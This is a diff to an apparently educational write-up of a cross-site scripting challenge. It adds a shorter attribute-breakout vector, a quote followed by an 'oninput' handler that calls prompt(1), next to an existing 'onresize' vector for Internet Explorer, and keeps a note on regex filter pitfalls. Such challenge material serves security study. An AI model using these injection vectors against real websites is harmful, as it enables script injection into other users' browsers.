@@ -252,7 +252,13 @@ But as we have already learned, in MSIE we can use `onresize` and things will sm
 "onresize
 ="prompt(1)
 ```
- 
+
+Found in google, we got a shorter vector.IE9+ & other browser
+```html
+"oninput
+="prompt(1)
+```
+
 ### Background Info
 
 Nothing too special here. Just keep in mind: There are pitfalls in regular expressions in many places. Sometimes, by turning an input into an image-input, we can turn a hard-to exploit XSS vulnerability into something that executes without user interaction. Think `type="hidden"` for example.
